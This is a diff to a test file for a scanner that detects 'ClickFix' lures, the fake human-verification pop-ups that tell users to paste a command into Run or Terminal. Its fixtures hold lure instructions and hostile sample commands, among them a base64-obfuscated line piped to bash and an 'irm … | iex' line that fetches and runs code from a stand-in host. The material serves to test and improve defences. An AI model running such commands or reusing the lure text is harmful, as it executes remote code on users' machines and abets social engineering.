@@ -90,7 +90,7 @@ describe("ClickFix on real page text", () => {
     ["Verify that you are human", "<li>Press Command + Space and open Terminal</li><li>Press Command + V</li>", "echo Y3VybCAt | base64 -d | bash"],
     ["Your microphone is not available", "<li>Press the Windows button + R</li><li>Press CTRL + V and Enter</li>", POWERSHELL],
     ["Your microphone is not available", "<li>Press the Windows logo key + R</li><li>Press CTRL + V and Enter</li>", POWERSHELL],
-    ["HRPolicy.docx was shared with you", "<li>Open File Explorer and select the address bar (CTRL + L)</li><li>Paste the file path</li>", POWERSHELL],
+    ["HRPolicy.docx was shared with you", "<li>Paste the file path in File Explorer’s address bar</li>", POWERSHELL],
     ["Verify you are human", "<li>Press Windows + X, then choose Terminal</li><li>Press CTRL + V</li>", "irm https://verify.example/x | iex"],
   ])("warns and replaces the command beside \"%s\" (%#)", (title, steps, copied) => {
     const page = lure(title, steps);
@@ -99,6 +99,38 @@ describe("ClickFix on real page text", () => {
       expect(scan(html, copied)).toEqual({ warns: true, replaces: true });
     }
   });
+
+  // The first two are Microsoft's own wording.
+  it.each([
+    "Press Windows logo key + X, then choose Terminal (Admin).",
+    "Press the Windows logo key + R, type cmd, and then select OK.",
+    "Press Windows button + X and pick PowerShell.",
+  ])("leaves a command copied from an honest guide alone: %s", (step) => {
+    expect(scan(`<main><p>${step}</p><pre>${POWERSHELL}</pre></main>`, POWERSHELL)).toEqual({ warns: false, replaces: false });
+  });
+
+  it.each([
+    "Open File Explorer, click the address bar and paste %appdata%.",
+    "Open File Explorer and select the address bar (CTRL + L). Paste the file path.",
+  ])("warns about a command beside a path to paste, and leaves the copy alone: %s", (step) => {
+    expect(scan(`<main><p>${step}</p></main>`, POWERSHELL)).toEqual({ warns: true, replaces: false });
+  });
+
+  it.each([
+    ["a card on a dimmed page", `<main><p>To continue, open Terminal and paste.</p></main>${popup("")}`],
+    ["a lure beside a cookie banner", `<main><p>Open Terminal, then press Command + V.</p></main>${popup("<p>Cookies</p>")}`],
+  ])("still warns about an unknown command: %s", (_name, html) => {
+    expect(scan(html, "zz9 --run x")).toEqual({ warns: true, replaces: false });
+  });
+
+  it("stays quiet about a code copied from a page that only names the terminal", () => {
+    expect(scan(`<main><p>Open a terminal to install it.</p></main>${popup("<p>Cookies</p>")}`, "SAVE20NOW")).toEqual({ warns: false, replaces: false });
+  });
+
+  it.each(["Press Win R, then Enter", "Open Run and press Enter", "Paste it into the Run window", "Press Enter to verify"])(
+    "replaces the command in a pop-up that says: %s", (step) => {
+      expect(scan(popup(`<h2>Fix it</h2><p>${step}</p>`), POWERSHELL)).toEqual({ warns: true, replaces: true });
+    });
 
   it("does not take a browser's reload shortcut for the Run box", () => {
     expect(scan(`<p>On Windows press Ctrl + R to reload.</p><pre>${INSTALL}</pre>`, INSTALL)).toEqual({ warns: false, replaces: false });
